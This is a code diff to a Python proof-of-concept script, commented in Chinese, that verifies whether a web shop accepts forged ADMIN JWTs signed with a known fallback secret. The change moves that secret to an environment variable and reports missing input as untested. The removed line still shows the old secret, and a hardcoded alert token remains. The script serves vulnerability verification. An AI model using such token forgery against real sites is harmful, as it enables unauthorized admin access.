@@ -22,7 +22,7 @@ BASE = os.environ.get("SITE_BASE", "")
 SHARECODE = os.environ.get("SHARECODE", "")
 if not BASE or not SHARECODE:
     sys.exit("缺少环境变量 SITE_BASE / SHARECODE（分享码不入库，请显式注入）")
-FALLBACK_JWT_SECRET = "fresh-ecommerce-mock-jwt-secret-2026-do-not-use-in-prod"
+FALLBACK_JWT_SECRET = os.environ.get('POC_JWT_SECRET', '')  # 旧版硬编码兜底密钥已随 #16 从仓库移除，需要时由环境注入
 FALLBACK_ALERT_TOKEN = "fresh-demo-alert-token"
 
 
@@ -88,14 +88,23 @@ def main():
     print(f"   HTTP {st} -> {txt[:300]}")
 
     print("\n== 1) JWT 兜底密钥：用已知 FALLBACK 密钥伪造 ADMIN 令牌，打管理员总览 ==")
-    forged = forge_jwt(FALLBACK_JWT_SECRET, 1, "ADMIN")
-    st, txt = get("/api/admin/overview", token=forged)
-    print(f"   HTTP {st} -> {txt[:300]}")
-    if st == 200 and '"code":200' in txt and '"totalUsers"' in txt:
-        print("   [确认] 线上使用了兜底密钥：伪造 ADMIN 令牌成功读取管理员数据 —— 严重漏洞！")
-    elif st == 200 and '"code":500' in txt and "无权执行" in txt:
-        print("   [确认] 令牌验签通过（说明线上 JWT 密钥 = 兜底密钥），只是该 userId 非 ADMIN；伪造已可行。")
+    if not FALLBACK_JWT_SECRET:
+        # 旧版硬编码兜底密钥已随 #16 从仓库移除。这一项只有操作者显式注入待验历史密钥时才成立；
+        # 没注入就是「未测」，不能让它顺着 else 分支被读成「安全」。
+        print("   [跳过] 未注入 POC_JWT_SECRET：无法复验历史兜底密钥是否仍生效（需自行注入待验密钥）")
+        forged = None
     else:
+        forged = forge_jwt(FALLBACK_JWT_SECRET, 1, "ADMIN")
+    if forged is None:
+        st, txt = 0, ""
+    else:
+        st, txt = get("/api/admin/overview", token=forged)
+        print(f"   HTTP {st} -> {txt[:300]}")
+    if forged and st == 200 and '"code":200' in txt and '"totalUsers"' in txt:
+        print("   [确认] 线上使用了兜底密钥：伪造 ADMIN 令牌成功读取管理员数据 —— 严重漏洞！")
+    elif forged and st == 200 and '"code":500' in txt and "无权执行" in txt:
+        print("   [确认] 令牌验签通过（说明线上 JWT 密钥 = 兜底密钥），只是该 userId 非 ADMIN；伪造已可行。")
+    elif forged:
         print("   [未确认] 返回 401/其它：线上可能已注入自定义 JWT_SECRET，兜底未生效（或网络受限）。")
 
     print("\n== 2) 内部告警硬编码令牌：用已知 FALLBACK 令牌打公开 dispatch（userIds=[]，零污染） ==")
